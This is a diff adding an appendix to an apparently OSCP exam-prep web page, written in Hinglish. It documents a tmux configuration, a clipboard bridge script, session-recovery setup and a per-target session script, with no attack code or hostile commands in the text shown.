+<li>[ ] Public PoC/reproducer</li>
+<li>[ ] Reliability</li>
+<li>[ ] Detection/validation command</li>
+<li>[ ] Primary reference</li>
+</ul>
+<p><strong>Zaroori baat:</strong> distro vendors aksar upstream jaisi dikhne wali version string badle bina
+security fixes backport kar dete hain. Kisi target ko vulnerable ghoshit karne se pehle hamesha distro
+package revision/security tracker check karo.</p>
+<p>Primary references:</p>
+<ul>
+<li>NVD: <a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li>
+<li>Microsoft MSRC: <a data-pre-exam-only href="https://msrc.microsoft.com/" target="_blank" rel="noopener noreferrer">https://msrc.microsoft.com/ ↗</a></li>
+<li>Ubuntu Security: <a data-pre-exam-only href="https://ubuntu.com/security/notices" target="_blank" rel="noopener noreferrer">https://ubuntu.com/security/notices ↗</a></li>
+<li>Debian Security Tracker: <a data-pre-exam-only href="https://security-tracker.debian.org/" target="_blank" rel="noopener noreferrer">https://security-tracker.debian.org/ ↗</a></li>
+<li>Exploit-DB: <a data-pre-exam-only href="https://www.exploit-db.com/" target="_blank" rel="noopener noreferrer">https://www.exploit-db.com/ ↗</a></li>
+</ul>
+</details>
+<hr/>
+
+<hr/>
+<h2 id="ref-appendix-a-tmux">APPENDIX A — tmux setup &amp; operator runbook (exam se pehle / reference)</h2>
+<blockquote><p><strong>29 Nov 2026 ke content fix (roast #135/#214) se yahan le jaya gaya:</strong> is appendix me poori tmux configuration, clipboard setup aur exam ke dauraan wala operator runbook hai jo pehle is file ke upar hota tha (sections 1.3 aur “During exam”). Ye exam se pehle ki setup aur reference material hai — exam day se pehle install aur test karo, phir is file ko host discovery (section 2) se shuru karo. Isme kuch delete nahi hua; anchor IDs waise ke waise hain, isliye <code>#ref-1-3-tmux-setup-never-work-without-it</code> aur <code>#ref-exam-tmux-operator-runbook</code> ke purane links ab bhi kaam karte hain.</p></blockquote>
+<details id="ref-1-3-tmux-setup-never-work-without-it">
+<summary>🖥️ 1.3 tmux Setup — Night Ops theme, kaam karta desktop clipboard, automatic evidence logging</summary>
+<p><strong>Ek installer, ek clipboard implementation, ek padhne layak theme.</strong> Pichli manual configuration me takraane wale clipboard plugins the aur koi active theme nahi tha. Ye updated setup saari scripts install karta hai, maujooda ~/.tmux.conf aur ~/.tmux-theme.conf ka backup leta hai, active sessions bachata hai, aur tmux display environment refresh karta hai. Kaam karta provider test string copy karke, use wapas padh kar aur tumhara clipboard restore karke pakka kiya jata hai. Graphical Kali desktop par <strong>exam day se pehle</strong> install aur test karo.</p>
+<h3>Ek baar ki installation (Kali)</h3>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">git clone https://github.com/anupamjaiswall/OSCP-web-app.git
+cd OSCP-web-app
+bash tmux/install.sh
+bash tmux/install.sh --check
+# Agar dependencies pehle se installed hain: bash tmux/install.sh --no-apt
+# Agar Git access seemit hai: bash tmux/install.sh --no-plugins
+# Kabhi bhi reload karo: tmux source-file ~/.tmux.conf
+# Asli roundtrip test, pichla clipboard restore karke:
+~/bin/clipboard.sh check
+# Tmux buffer se emergency X11 fallback:
+tmux save-buffer - | xclip -selection clipboard</code></pre>
+<p><b>Kya install hota hai:</b> ~/.tmux.conf, ~/.tmux-theme.conf, aur ~/bin/clipboard.sh, tmux-mouse.conf, tmux-splits.conf, tmux-log.sh, tmux-start-log.sh, clean-logs.sh, target.sh, fix-tmux-prefix.sh. Installer timestamp wale backups rakhta hai. Ye chalte hue tmux server ko sessions khatm kiye bina update kar sakta hai.</p>
+<h3>Visual design — OSCP Night Ops</h3>
+<p>Gehra charcoal status bar, garam amber OSCP/session label, teal highlighted active window aur active pane borders, dikhai dene wala <b>PREFIX</b> indicator, padhne layak pane command labels, clock aur host. tmux 256-colour styles aur aam fonts use karta hai (Nerd Fonts ya Powerline zaroori nahi). Theme ko SABSE AAKHIR me source karo, plugins ke baad.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-tmux"># OSCP Night Ops — high-contrast amber + tactical teal, koi khaas font zaroori nahi.
+set -g status on
+set -g status-position bottom
+set -g status-interval 5
+set -g status-justify left
+set -g status-style 'bg=colour234,fg=colour252'
+set -g status-left-length 55
+set -g status-right-length 90
+
+set -g status-left '#[bg=colour172,fg=colour234,bold] OSCP #[bg=colour236,fg=colour252,bold] #{session_name} #[default] '
+set -g window-status-separator ' '
+set -g window-status-format '#[bg=colour236,fg=colour245] #I:#W#{?window_flags,#{window_flags},} #[default]'
+set -g window-status-current-format '#[bg=colour37,fg=colour232,bold] #I:#W#{?window_flags,#{window_flags},} #[default]'
+set -g window-status-activity-style 'fg=colour214,bg=colour236,bold'
+set -g window-status-bell-style 'fg=colour196,bg=colour236,bold'
+set -g status-right '#{?client_prefix,#[bg=colour214,fg=colour232,bold] PREFIX #[default] ,}#[fg=colour109]#{host_short} #[fg=colour245]| #[fg=colour180]%a %d %b #[fg=colour250,bold]%H:%M '
+
+set -g pane-border-style 'fg=colour239'
+set -g pane-active-border-style 'fg=colour37'
+set -g pane-border-status top
+set -g pane-border-format '#[fg=colour109] #{pane_index} #[fg=colour243]#{pane_current_command} '
+set -g message-style 'bg=colour24,fg=colour255,bold'
+set -g message-command-style 'bg=colour236,fg=colour229'
+set -g mode-style 'bg=colour172,fg=colour232,bold'
+set -g clock-mode-colour colour172
+set -g display-panes-colour colour172
+set -g display-panes-active-colour colour37
+set -g display-time 2500</code></pre>
+<h3>Copy aur paste — Kali GUI, SSH aur Termux</h3>
+<p><kbd>Ctrl+A</kbd> phir <kbd>[</kbd>, <kbd>v</kbd> dabao, select karo aur chhota <kbd>y</kbd> dabao (ya bada <kbd>Y</kbd>): internal tmux buffer aur tumhare Kali graphical clipboard DONO me copy karta hai. GUI apps me <kbd>Ctrl+V</kbd> se paste karo (ya terminal me <kbd>Ctrl+Shift+V</kbd>); <kbd>Ctrl+A</kbd> phir <kbd>]</kbd> tmux buffer se paste karta hai. Mouse drag karke chhodna bhi copy karta hai. Middle click tmux buffer paste karta hai, siwaye jahan interactive apps event pakad lein; <kbd>Shift+drag</kbd> terminal-native selection use kar sakta hai.</p>
+<p>Installer ab asal clipboard roundtrip verify karta hai aur pichla clipboard restore karta hai. Kali GUI ke liye helper Wayland ko X11 se pehle rakhta hai; Android Termux installed hone par Termux:API use kar sakta hai. tmux supported SSH/host terminals ke liye OSC52 bhi enable karta hai. Ye ek hi clipboard text ke alag raaste hain. VM ko ab bhi dono dishaon wala guest clipboard integration chahiye ho sakta hai, aur kuch terminals security ke liye OSC52 rok dete hain.</p>
+
+<h4>Clipboard troubleshooting — jab normal copy kaam kare lekin tmux selection na kare</h4>
+<p><strong>Natija: hal nahi hua — workaround ke roop me <code>y</code> + <code>Ctrl+A ]</code> use karo.</strong> <strong>Dekha gaya diagnostic case (Kali X11 / Windows host):</strong> <code>~/bin/clipboard.sh check</code> pass hua, aur helper ko tmux pane ke andar seedha chalane par exit code 0 aaya; <code>xclip -selection clipboard -o</code> ne phir test string print ki. Ye pakka karta hai ki helper aur desktop clipboard pane se kaam karte hain, lekin ye prove <em>nahi</em> karta ki tmux copy-mode helper ko sahi tareeke se bula raha hai. <code>y</code> binding wala asthaayi runtime <code>bash "$HOME/bin/clipboard.sh" copy</code> use karne se masla hal nahi hua. Us asthaayi binding ko pakka fix mat maano, aur sirf is lakshan ke liye installer dobara mat chalao.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Asar wale tmux pane ke andar chalao; seedha bridge test
+printf 'TMUX-DIRECT-TEST-123' | "$HOME/bin/clipboard.sh" copy
+echo "Bridge exit code: $?"
+xclip -selection clipboard -o
+echo
+
+# Server environment aur asli vi copy-mode table dekho
+tmux show-environment -g DISPLAY 2>&1   # yahan error ka matlab hai "server environment me set nahi hai" — YAHI finding hai; desktop terminal se naya server shuru karo
+tmux show-environment -g XAUTHORITY 2>&1
+tmux list-keys -T copy-mode-vi
+</code></pre>
+<p>Agar direct test <code>TMUX-DIRECT-TEST-123</code> print kare, to buffer capture ko desktop clipboard transfer se alag karke aage badho:</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Pehle maujooda internal buffer dekho (purana ya khaali ho sakta hai)
+tmux show-buffer
+
+# Ctrl+A phir [ se copy-mode me jao, Space aur movement se text chuno,
+# phir y dabao. Prompt par wapas aakar dono jagahen dekho:
+tmux show-buffer
+xclip -selection clipboard -o
+echo</code></pre>
+<ul>
+<li>Agar <code>tmux show-buffer</code> me naya selection hai lekin <code>xclip</code> khaali ya bina badla hai, to copy-pipe binding/command aur uske error output par dhyaan do.</li>
+<li>Agar tmux buffer khaali ya bina badla hai, to copy-mode me ghusne, selection banane, active key table (<code>copy-mode-vi</code> banam <code>copy-mode</code>), aur <code>tmux list-keys</code> se dikhne wali binding par dhyaan do.</li>
+<li>Agar direct bridge test sirf tmux ke andar fail ho, to configuration badalne se pehle pane environment aur tmux server environment (<code>DISPLAY</code>, <code>XAUTHORITY</code>, aur <code>WAYLAND_DISPLAY</code>) ki tulna karo.</li>
+</ul>
+<p>Ek baar me ek nishana bandha badlaav karo aur dobara test karo. Night Ops theme aur maujooda backups ko waise hi rakho; pakki config edit sirf tab karo jab fail hone wala stage pehchan liya jaye.</p>
+
+<h4>Script source — tmux/clipboard.sh (offline fallback)</h4>
+<p><a data-pre-exam-only href="tmux/clipboard.sh">tmux/clipboard.sh ↗</a> tmux/install.sh se install hoti hai. Zaroorat pade to standalone copy (is repo me tmux/clipboard.sh par vendored — GitHub download zaroori nahi; script neeche inlined hai, 3 Dec 2026 ko check ki gayi):</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">mkdir -p ~/bin
+cp tmux/clipboard.sh ~/bin/clipboard.sh
+chmod 700 ~/bin/clipboard.sh
+# Active oscp-clipboard-test roundtrip; pichla clipboard restore karta hai
+~/bin/clipboard.sh check</code></pre>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">#!/usr/bin/env bash
+# OSCP clipboard bridge. Tmux copy-pipe ke liye; koi secret clipboard data log nahi hota.
+# Kali X11/XWayland, Wayland aur Android Termux (Termux:API ke saath) support karta hai.
+set -euo pipefail
+
+# Command substitution terminal newlines gira deta hai. Pehle marker jodne se
+# wo bach jate hain (text selection me Bash variables me NUL byte nahi ho sakta).
+read_stdin() {
+  local value
+  value="$(cat &amp;&amp; printf '\036')" || return 1
+  CLIP_TEXT="${value%$'\036'}"
+}
+CLIP_TEXT=''
+READ_TEXT=''
+
+# Jab maujood ho to pehle Wayland try karo, phir X11 (XWayland fallbacks ke liye zaroori).
+routes() {
+  if command -v termux-clipboard-set &gt;/dev/null 2&gt;&amp;1 &amp;&amp;
+     command -v termux-clipboard-get &gt;/dev/null 2&gt;&amp;1 &amp;&amp;
+     [[ "${PREFIX:-}" == *com.termux* || -n "${TERMUX_VERSION:-}" ]]; then
+    printf '%s\n' termux
+  fi
+  if [[ -n "${WAYLAND_DISPLAY:-}" ]]; then
+    if command -v wl-copy &gt;/dev/null 2&gt;&amp;1 &amp;&amp; command -v wl-paste &gt;/dev/null 2&gt;&amp;1; then
+      printf '%s\n' wayland
+    fi
+  fi
+  if [[ -n "${DISPLAY:-}" ]]; then
+    if command -v xclip &gt;/dev/null 2&gt;&amp;1; then printf '%s\n' xclip; fi
+    if command -v xsel &gt;/dev/null 2&gt;&amp;1; then printf '%s\n' xsel; fi
+  fi
+}
+
+# Toote X11/Wayland socket ya gayab Termux:API Android app ko interactive tmux copy
+# hamesha ke liye atkane se roko. coreutils timeout optional hai.
+bounded() {
+  if command -v timeout &gt;/dev/null 2&gt;&amp;1; then
+    timeout 7s "$@"
+  else
+    "$@"
+  fi
+}
+write_route() {
+  case "$1" in
+    termux) bounded termux-clipboard-set ;;
+    wayland) bounded wl-copy --type text/plain ;;
+    xclip) bounded xclip -selection clipboard -in &gt;/dev/null ;;
+    xsel) bounded xsel --clipboard --input &gt;/dev/null ;;
+    *) return 1 ;;
+  esac
+}
+read_route() {
+  case "$1" in
+    termux) bounded termux-clipboard-get ;;
+    wayland) bounded wl-paste --no-newline ;;
+    xclip) bounded xclip -selection clipboard -out ;;
+    xsel) bounded xsel --clipboard --output ;;
+    *) return 1 ;;
+  esac
+}
+read_into() {
+  local value
+  value="$(read_route "$1" &amp;&amp; printf '\036')" || return 1
+  READ_TEXT="${value%$'\036'}"
+}
+# Copy kiya content logs me kabhi echo mat karo. Agar pehla provider hai lekin
+# uska graphical socket stale ya permission-denied hai to agla provider try karo.
+copy() {
+  local r
+  read_stdin
+  while IFS= read -r r; do
+    [[ -n "$r" ]] || continue
+    if printf '%s' "$CLIP_TEXT" | write_route "$r" 2&gt;/dev/null; then
+      return 0
+    fi
+  done &lt; &lt;(routes)
+  printf '%s\n' '[OSCP] Local clipboard unavailable. tmux buffer is retained; OSC52 may still work in a compatible terminal.' &gt;&amp;2
+  return 1
+}
+paste() {
+  local r
+  while IFS= read -r r; do
+    [[ -n "$r" ]] || continue
+    if read_route "$r" 2&gt;/dev/null; then return 0; fi
+  done &lt; &lt;(routes)
+  printf '%s\n' '[OSCP] Cannot read local system clipboard. Check DISPLAY/WAYLAND_DISPLAY, XAUTHORITY, Termux:API or your SSH terminal.' &gt;&amp;2
+  return 1
+}
+
+# ASLI roundtrip karo, phir turant test se pehle wala clipboard restore karo.
+# Jis provider ke paas sirf installed executable hai wo kaam karta nahi gina jata.
+check() {
+  local r old probe got restored=0 attempted=0
+  printf '[OSCP] Clipboard: DISPLAY=%s WAYLAND_DISPLAY=%s XDG_SESSION_TYPE=%s SSH=%s\n' \
+    "${DISPLAY:-unset}" "${WAYLAND_DISPLAY:-unset}" "${XDG_SESSION_TYPE:-unset}" \
+    "${SSH_CONNECTION:+yes}"
+  while IFS= read -r r; do
+    [[ -n "$r" ]] || continue
+    attempted=1
+    if ! read_into "$r" 2&gt;/dev/null; then
+      echo "[OSCP] $r is present, but cannot read the clipboard/session." &gt;&amp;2
+      continue
+    fi
+    old="$READ_TEXT"
+    probe="OSCP-clipboard-test-$$-$(date +%s)"
+    if ! printf '%s' "$probe" | write_route "$r" 2&gt;/dev/null; then
+      echo "[OSCP] $r cannot write the desktop clipboard." &gt;&amp;2
+      continue
+    fi
+    got=''
+    if read_into "$r" 2&gt;/dev/null; then got="$READ_TEXT"; fi
+    # Results print karne se pehle restore karo, nakam verification par bhi.
+    if printf '%s' "$old" | write_route "$r" 2&gt;/dev/null; then restored=1; fi
+    if [[ "$got" == "$probe" ]]; then
+      echo "[OSCP] PASS: $r desktop clipboard roundtrip; original clipboard restored=$restored."
+      return 0
+    fi
+    echo "[OSCP] FAIL: $r wrote but clipboard readback mismatched." &gt;&amp;2
+  done &lt; &lt;(routes)
+  if (( attempted == 0 )); then
+    echo '[OSCP] No local clipboard provider in this session.' &gt;&amp;2
+  fi
+  echo '[OSCP] tmux buffer still works. For remote/VM host clipboard, use a terminal with OSC52 support or enable VM clipboard sharing.' &gt;&amp;2
+  return 1
+}
+case "${1:-}" in
+  copy) copy ;;
+  paste) paste ;;
+  check|test) check ;;
+  *) echo "Usage: ${0##*/} copy|paste|check" &gt;&amp;2; exit 2 ;;
+esac</code></pre>
+<h4>Standalone mouse config source (offline uplabdh)</h4>
+<p><a data-pre-exam-only href="tmux/tmux-mouse.conf">tmux-mouse.conf Download karo ↗</a> (is repo me tmux/tmux-mouse.conf par vendored — GitHub download zaroori nahi; config neeche inlined hai, 3 Dec 2026 ko check ki gayi); aam taur par tmux/install.sh ise ~/bin/tmux-mouse.conf par install karta hai.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-tmux"># OSCP clipboard: DONO local graphical clipboard aur compatible client/SSH OSC52.
+# Copy-mode hamesha tmux ka apna buffer save karta hai, bahari clipboard na ho tab bhi.
+# Tmux ka OSC52 raasta SSH par host OS tak bhi pahunchta hai agar terminal support kare.
+# Kali local copy-pipe ~/bin/clipboard.sh use karta hai (Wayland, X11 ya Termux).
+set-option -g mouse on
+set-window-option -g mode-keys vi
+set-option -s set-clipboard on
+bind-key -T copy-mode-vi v send-keys -X begin-selection
+bind-key -T copy-mode-vi y send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+bind-key -T copy-mode-vi Y send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+bind-key -T copy-mode-vi Enter send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+bind-key -T copy-mode-vi MouseDragEnd1Pane send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+bind-key -T copy-mode MouseDragEnd1Pane send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+# Middle click tmux buffer paste karta hai; mouse-aware applications bachao.
+bind-key -n MouseDown2Pane select-pane -t= \; if-shell -F '#{||:#{pane_in_mode},#{mouse_any_flag}}' 'send-keys -M' 'paste-buffer -p -t='</code></pre>
+<h3>Poori ~/.tmux.conf — pakki installed configuration</h3>
+<p>Saari copy bindings aur visual styling optional plugins ke baad source hoti hain. Installed file hi pakki hai; us par purane tmux-yank tukde mat chipkao.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-tmux"># OSCP tmux — exam-safe, ek lagatar configuration.
+# ~/.tmux.conf ki tarah installed. Pichli file tmux/install.sh ne backup ki.
+unbind-key C-b
+set-option -g prefix C-a
+bind-key -T prefix C-a send-prefix
+set-option -g mouse on
+set-option -g history-limit 100000
+set-option -g focus-events on
+set-option -g allow-rename off
+set-window-option -g automatic-rename off
+set-window-option -g remain-on-exit on
+set-window-option -g mode-keys vi
+set-option -g renumber-windows on
+# OSC52 SSH ke paar terminal/host tak pahunchta hai jab wo terminal support kare.
+# Local clipboard copies iske alawa ~/bin/clipboard.sh ko bhi pipe hoti hain.
+set-option -s set-clipboard on
+# Reattach par, purane login ki jagah taaza GUI variables import karo.
+set-option -g update-environment 'DISPLAY SSH_ASKPASS SSH_AUTH_SOCK SSH_AGENT_PID SSH_CONNECTION WINDOWID XAUTHORITY WAYLAND_DISPLAY XDG_SESSION_TYPE XDG_RUNTIME_DIR DBUS_SESSION_BUS_ADDRESS'
+
+# Ctrl+A phir | = side-by-side; Ctrl+A phir - = upar/neeche.
+bind-key -T prefix | split-window -h -c '#{pane_current_path}'
+bind-key -T prefix - split-window -v -c '#{pane_current_path}'
+bind-key -T prefix h select-pane -L
+bind-key -T prefix j select-pane -D
+bind-key -T prefix k select-pane -U
+bind-key -T prefix l select-pane -R
+bind-key -T prefix H resize-pane -L 5
+bind-key -T prefix J resize-pane -D 5
+bind-key -T prefix K resize-pane -U 5
+bind-key -T prefix L resize-pane -R 5
+bind-key -T prefix X kill-pane
+bind-key -T prefix r source-file ~/.tmux.conf \; display-message 'OSCP tmux reloaded'
+bind-key -T prefix [ copy-mode
+bind-key -T prefix ] paste-buffer
+bind-key -T copy-mode-vi v send-keys -X begin-selection
+bind-key -T prefix S run-shell 'mkdir -p "$HOME/oscp/logs"; chmod 700 "$HOME/oscp/logs"; tmux capture-pane -p -S - &gt; "$HOME/oscp/logs/pane-$(date +%F_%H%M%S).txt"' \; display-message 'Scrollback saved locally'
+
+# Timestamp wali per-pane recording (pipe-pane -o duplicate pipes rokta hai).
+set-hook -g after-new-session 'run-shell -b "$HOME/bin/tmux-start-log.sh #{pane_id}"'
+set-hook -g after-new-window 'run-shell -b "$HOME/bin/tmux-start-log.sh #{pane_id}"'
+set-hook -g after-split-window 'run-shell -b "$HOME/bin/tmux-start-log.sh #{pane_id}"'
+
+# Persistent recovery data home directory ke neeche rehta hai, /tmp me nahi.
+# Socket path tmux server shuru hone se pehle TMUX_TMPDIR se set hota hai.
+# Reboot recovery supported layout/state restore karta hai, live processes ya VPNs nahi.
+set-option -g @resurrect-dir '~/.local/share/tmux/resurrect'
+set-option -g @continuum-restore 'on'
+set-option -g @continuum-save-interval '15'
+
+# TPM plugins; Ctrl+A phir Shift+I (bada I) se install karo.
+set-option -g @plugin 'tmux-plugins/tpm'
+set-option -g @plugin 'tmux-plugins/tmux-resurrect'
+set-option -g @plugin 'tmux-plugins/tmux-continuum'
+if-shell 'test -f "$HOME/.tmux/plugins/tpm/tpm"' 'run-shell "$HOME/.tmux/plugins/tpm/tpm"'
+
+# AAKHIR ME: plugins load hone par bhi custom clipboard bindings aur styles rakho.
+source-file ~/bin/tmux-mouse.conf
+source-file ~/.tmux-theme.conf</code></pre>
+<h3>Persistent tmux socket + reboot recovery</h3>
+<p><strong>Do alag surakshayein:</strong> <code>TMUX_TMPDIR</code> socket ko <em>naye tmux servers</em> ke liye asthaayi <code>/tmp</code> se bahar le jata hai; tmux-resurrect aur tmux-continuum recover hone layak session layout/state save karte hain taaki reboot ke baad use restore kiya ja sake. Sirf persistent socket directory server process ko reboot ke paar zinda nahi rakh sakti. Installer tumhari Bash/Zsh startup file me <code>TMUX_TMPDIR="$HOME/.local/state/tmux"</code> set karta hai aur recovery snapshots <code>~/.local/share/tmux/resurrect/</code> par rehte hain. Naya tmux server shuru karne se pehle naya terminal kholo. Chalta hua server is badlaav se na hataya jata hai na khatm kiya jata hai.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Setup install/update karo; ye private persistent directories banata hai
+bash tmux/install.sh
+# Naya terminal kholo, phir tmux shuru karne se pehle environment pakka karo
+printf 'TMUX_TMPDIR=%s\n' "${TMUX_TMPDIR:-unset}"
+mkdir -p ~/.local/state/tmux ~/.local/share/tmux/resurrect
+find ~/.local/share/tmux/resurrect -maxdepth 1 -type f -ls
+
+# Tmux ke andar: Ctrl+A, phir listed TPM plugins install karne ke liye Shift+I.
+# Haath se save: Ctrl+A, phir Ctrl+S (prefix + C-s; S ke liye Ctrl dabaye rakho).
+# Restore: Ctrl+A, phir Ctrl+R (prefix + C-r; R ke liye Ctrl dabaye rakho).
+# Inhe khaali Ctrl+A phir S se confuse mat karo, wo pane scrollback save karta hai.</code></pre>
+<p>Continuum har 15 minute me save karta hai aur tmux shuru hone par restoration ki koshish karta hai. Reboot se pehle pakka karo ki snapshot file maujood hai. Restore hue panes live commands, listeners, VPN tunnels, ya har application ki andar ki sthiti dobara shuru nahi karte; notes, scan output, aur evidence <code>~/oscp/</code> ke andar files me rakho. Recovery ke baad kabhi mat maano ki listener ya scan ab bhi chal raha hai.</p>
+<h3>tmux pane splitting — visual disha</h3>
+<p><kbd>Ctrl+A</kbd> phir <kbd>|</kbd> = <b>VERTICAL divider</b> (left/right panes). <kbd>Ctrl+A</kbd> phir <kbd>-</kbd> = <b>HORIZONTAL divider</b> (top/bottom panes). Neeche wala source LAST override un plugins ko theek karta hai jo inhe badal dete hain.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Is repo me tmux/tmux-splits.conf par vendored hai (3 Dec 2026 ko check kiya) — checkout se copy karo, download zaroori nahi.
+cp tmux/tmux-splits.conf ~/bin/tmux-splits.conf
+tmux source-file ~/bin/tmux-splits.conf
+tmux list-keys -T prefix | grep split-window</code></pre>
+<h4>Standalone split-key override (offline uplabdh)</h4>
+<pre class="ref-code" data-copy-plain="true"><code class="language-tmux"># OSCP tmux split orientation — visual dividers, tmux -h/-v naam nahi.
+# Agar doosre configs/plugins split bindings override karein to ise AAKHIR me source karo:
+#   tmux source-file ~/bin/tmux-splits.conf
+#
+# Ctrl+A phir | : vertical baantne wali LINE (panes LEFT | RIGHT).
+# Ctrl+A phir - : horizontal baantne wali LINE (panes TOP / BOTTOM).
+# Tmux -h panes horizontally (side by side) rakhta hai, jabki -v unhe stack karta hai.
+# Divider orientation batate samay ye flags mat badlo.
+
+unbind-key -T prefix |
+unbind-key -T prefix -
+bind-key -T prefix | split-window -h -c '#{pane_current_path}'
+bind-key -T prefix - split-window -v -c '#{pane_current_path}'</code></pre>
+<h3>Chalte tmux me Ctrl+A theek karo</h3>
+<p>Panes band kiye bina, tmux ke andar neeche wala chalao. Persistent repair helper tmux/install.sh me shaamil hai.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">tmux set-option -g prefix C-a
+tmux bind-key -T prefix C-a send-prefix
+tmux show-options -gv prefix
+tmux list-keys -T prefix C-a
+~/bin/fix-tmux-prefix.sh
+tmux source-file ~/.tmux.conf</code></pre>
+<h3>~/bin/target.sh — har machine ke liye alag shell environment</h3>
+<p>Har target ko apna folder aur tmux session milta hai (recon 2×2 + shell/listener/http/notes windows). Ye pane bante waqt se sahi IP/DOMAIN/DC/LHOST/LPORT rakhta hai; <code>tmux set-environment</code> aane wale processes badalta hai, <b>khule shells nahi</b>. Log output har session/pane ke liye alag hai. Nmap apni scans/nmap directory banata hai.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">#!/usr/bin/env bash
+set -euo pipefail
+# Usage: target.sh IP [--domain DOMAIN --dc DC_IP --lport PORT]
+#        target.sh LABEL --ip IP [--domain DOMAIN --dc DC_IP]
+#        ~/bin/target.sh AD_set --domain DOMAIN --dc DC_IP  # sirf coordination
+if [[ $# -lt 1 ]]; then
+  echo "Usage: target.sh &lt;IP-or-label&gt; [--ip IPv4] [--domain DNS] [--dc DC] [--lport PORT]" &gt;&amp;2
+  exit 2
+fi
+target="$1"; shift
+[[ "$target" =~ ^[A-Za-z0-9][A-Za-z0-9._-]{0,62}$ ]] || { echo 'Invalid target label' &gt;&amp;2; exit 2; }
+ip='' domain='' dc='' lport=''
+is_ipv4() {
+  local a b c d
+  [[ "$1" =~ ^[0-9]{1,3}(\.[0-9]{1,3}){3}$ ]] || return 1
+  IFS=. read -r a b c d &lt;&lt;&lt; "$1"
+  (( 10#$a &lt;= 255 &amp;&amp; 10#$b &lt;= 255 &amp;&amp; 10#$c &lt;= 255 &amp;&amp; 10#$d &lt;= 255 ))
+}
+if is_ipv4 "$target"; then ip="$target"; fi
+while [[ $# -gt 0 ]]; do
+  [[ $# -ge 2 ]] || { echo "Missing value for $1" &gt;&amp;2; exit 2; }
+  case "$1" in
+    --ip) ip="$2"; is_ipv4 "$ip" || { echo 'Invalid --ip (expected IPv4)' &gt;&amp;2; exit 2; };;
+    --domain) domain="$2"; [[ "$domain" =~ ^[A-Za-z0-9._-]{1,190}$ ]] || { echo 'Invalid --domain (expected DNS name)' &gt;&amp;2; exit 2; };;
+    --dc) dc="$2"; [[ "$dc" =~ ^[A-Za-z0-9._-]{1,190}$ ]] || { echo 'Invalid --dc (expected DNS name/IP)' &gt;&amp;2; exit 2; };;
+    --lport) lport="$2"; [[ "$lport" =~ ^[0-9]{1,5}$ ]] || exit 2
+      (( 10#$lport &gt;= 1 &amp;&amp; 10#$lport &lt;= 65535 )) || exit 2;;
+    *) echo "Unknown option: $1" &gt;&amp;2; exit 2;;
+  esac
+  shift 2
+done
+# IP alag terminals se kabhi mat nikalo. Bina --ip wale label ki IP khaali hoti hai.
+dir="$HOME/oscp/$target"
+session="oscp_$(printf '%s' "$target" | tr '.' '_')"
+go() {
+  if [[ -n ${TMUX:-} ]]; then
+    tmux switch-client -t "=$session"
+  else
+    tmux attach-session -t "=$session"
+  fi
+}
+if tmux has-session -t "=$session" 2&gt;/dev/null; then
+  saved="$(tmux show-environment -t "=$session" TARGET 2&gt;/dev/null || true)"
+  [[ "$saved" == "TARGET=$target" ]] || { echo 'Session-name collision: choose a unique label' &gt;&amp;2; exit 1; }
+  echo "Reattaching $session (existing target variables are unchanged)."
+  go; exit 0
+fi
+# Session pehle shell shuru hone se PEHLE apne environment ke saath banta hai.
+# Khaali strings jaan-bujh kar tmux global env ke kisi IP/DOMAIN/DC/LPORT ko chhupa deti hain.
+lhost="$(ip -4 -o addr show dev tun0 2&gt;/dev/null | awk 'NR==1{split($4,a,"/");print a[1]}' || true)"
+mkdir -p "$dir"/{loot,exploits}
+touch "$dir/notes.md"   # notes window ye file kholti hai — iske bina vim khaali buffer kholta hai aur bina save notes detach par kho jate hain
+tmux new-session -d -s "$session" -n recon -c "$dir" \
+  -e "TARGET=$target" -e "IP=$ip" -e "DOMAIN=$domain" -e "DC=$dc" \
+  -e "LHOST=$lhost" -e "LPORT=$lport"
+for w in shell listener http notes; do tmux new-window -t "$session:" -n "$w" -c "$dir"; done
+tmux send-keys -t "$session:notes" 'vim notes.md' Enter
+tmux split-window -h -t "$session:recon" -c "$dir"
+tmux split-window -v -t "$session:recon.0" -c "$dir"
+tmux split-window -v -t "$session:recon.1" -c "$dir"
+tmux select-window -t "$session:recon"
+printf 'Created %-22s TARGET=%s IP=%s DOMAIN=%s DC=%s LHOST=%s LPORT=%s\n' \
+  "$session" "$target" "$ip" "$domain" "$dc" "$lhost" "$lport"
+[[ -n "$lhost" ]] || echo 'Warning: tun0 has no IPv4. Verify VPN and refresh LHOST inside panes.'
+go
+# Saare naye panes/windows session-specific environment variables lete hain.
+# Tmux set-environment AANE WALE processes badalta hai, maujooda shell variables NAHI.</code></pre>
+<h3>Exam se pehle verification aur troubleshooting</h3>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">bash tmux/install.sh --check
+tmux source-file ~/.tmux.conf
+tmux show-options -g prefix
+tmux show-options -g status
+tmux list-keys -T copy-mode-vi y
+tmux list-keys -T copy-mode-vi MouseDragEnd1Pane
+tmux list-keys -T root MouseDown2Pane
+tmux show-environment -g DISPLAY
+tmux show-environment -g WAYLAND_DISPLAY
+printf 'oscp-clipboard-test' | ~/bin/clipboard.sh copy
+~/bin/clipboard.sh paste; echo
+# Maujooda tmux copy buffer ke liye haath ka Linux X11 fallback:
+tmux save-buffer - | xclip -selection clipboard</code></pre>
